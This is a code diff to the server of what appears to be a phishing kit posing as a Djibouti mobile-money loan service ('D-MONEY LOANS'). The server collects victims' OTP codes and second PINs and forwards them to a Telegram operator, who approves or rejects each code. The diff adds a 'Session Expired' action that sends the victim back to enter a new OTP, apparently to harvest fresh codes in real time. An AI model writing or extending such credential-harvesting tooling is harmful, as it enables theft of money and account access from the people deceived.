@@ -35,6 +35,15 @@ const applications = new Map();
 let lastTelegramError = null;
 let saveQueue = Promise.resolve();
 
+function createDefaultRejectCounts() {
+  return {
+    otp: 0,
+    second_pin: 0,
+    session_expired: 0,
+    eligibility: 0
+  };
+}
+
 function loadApplicationsFromDisk() {
   try {
     if (!fs.existsSync(STORE_FILE)) return;
@@ -42,7 +51,13 @@ function loadApplicationsFromDisk() {
     const parsed = JSON.parse(raw);
     if (Array.isArray(parsed)) {
       for (const item of parsed) {
-        if (item && item.id) applications.set(item.id, item);
+        if (item && item.id) {
+          item.reject_counts = {
+            ...createDefaultRejectCounts(),
+            ...(item.reject_counts || {})
+          };
+          applications.set(item.id, item);
+        }
       }
       console.log(`Loaded ${applications.size} persisted application(s) from disk.`);
     }
@@ -108,12 +123,7 @@ function parseDjiboutiPhone(input) {
     digits = digits.slice(2);
   }
 
-  let local = '';
-  if (digits.startsWith('253')) {
-    local = digits.slice(3);
-  } else {
-    local = digits;
-  }
+  const local = digits.startsWith('253') ? digits.slice(3) : digits;
 
   if (!/^77\d{6}$/.test(local)) {
     return {
@@ -133,10 +143,9 @@ function escapeHtml(str) {
 }
 
 function recordRejection(appData, stageKey) {
-  appData.reject_counts = appData.reject_counts || {
-    otp: 0,
-    second_pin: 0,
-    eligibility: 0
+  appData.reject_counts = {
+    ...createDefaultRejectCounts(),
+    ...(appData.reject_counts || {})
   };
   appData.reject_counts[stageKey] = (appData.reject_counts[stageKey] || 0) + 1;
   appData.last_rejection = {
@@ -147,7 +156,10 @@ function recordRejection(appData, stageKey) {
 }
 
 function formatApplicationMessage(appData) {
-  const rc = appData.reject_counts || {};
+  const rc = {
+    ...createDefaultRejectCounts(),
+    ...(appData.reject_counts || {})
+  };
   const lines = [
     `🇩🇯 <b>D-MONEY LOANS DJIBOUTI — APPLICATION</b>`,
     `🆔 <b>ID:</b> <code>${escapeHtml(appData.id)}</code>`,
@@ -170,17 +182,17 @@ function formatApplicationMessage(appData) {
   }
   if (appData.otpCode) {
     lines.push(
-      `📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)}, rejections: ${rc.otp || 0})`
+      `📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)}, rejections: ${rc.otp})`
     );
   }
   if (appData.secondPin) {
     lines.push(
-      `🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)}, rejections: ${rc.second_pin || 0})`
+      `🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)}, rejections: ${rc.second_pin}, expired: ${rc.session_expired})`
     );
   }
   if (appData.eligibility_status !== 'none') {
     lines.push(
-      `✅ <b>Eligibility:</b> ${escapeHtml(appData.eligibility_status)} (rejections: ${rc.eligibility || 0})`
+      `✅ <b>Eligibility:</b> ${escapeHtml(appData.eligibility_status)} (rejections: ${rc.eligibility})`
     );
   }
 
@@ -201,10 +213,15 @@ function getPendingKeyboard(appData) {
       };
     case 'second_pin_waiting_admin':
       return {
-        inline_keyboard: [[
-          { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
-          { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` }
-        ]]
+        inline_keyboard: [
+          [
+            { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
+            { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` }
+          ],
+          [
+            { text: '⏳ Session Expired', callback_data: `pin2_expired:${id}` }
+          ]
+        ]
       };
     case 'eligibility_waiting':
       return {
@@ -318,11 +335,7 @@ app.post('/api/application', async (req, res) => {
     otp_status: 'none',
     second_pin_status: 'none',
     eligibility_status: 'none',
-    reject_counts: {
-      otp: 0,
-      second_pin: 0,
-      eligibility: 0
-    },
+    reject_counts: createDefaultRejectCounts(),
     last_rejection: null,
     tgMessageId: null,
     tgNotifId: null
@@ -423,10 +436,9 @@ app.get('/api/application/:id/status', (req, res) => {
     otp_status: appData.otp_status,
     second_pin_status: appData.second_pin_status,
     eligibility_status: appData.eligibility_status,
-    reject_counts: appData.reject_counts || {
-      otp: 0,
-      second_pin: 0,
-      eligibility: 0
+    reject_counts: {
+      ...createDefaultRejectCounts(),
+      ...(appData.reject_counts || {})
     },
     last_rejection: appData.last_rejection || null
   });
@@ -488,6 +500,13 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.current_stage = 'second_pin';
       recordRejection(appData, 'second_pin');
       confirmText = `❌ Second PIN Rejected (#${appData.reject_counts.second_pin})! User asked to retry.`;
+      break;
+    case 'pin2_expired':
+      appData.second_pin_status = 'expired';
+      appData.otp_status = 'expired';
+      appData.current_stage = 'otp_verification';
+      recordRejection(appData, 'session_expired');
+      confirmText = `⏳ Session Expired (#${appData.reject_counts.session_expired})! User redirected back to OTP page.`;
       break;
     case 'elig_approve':
       appData.eligibility_status = 'approved';
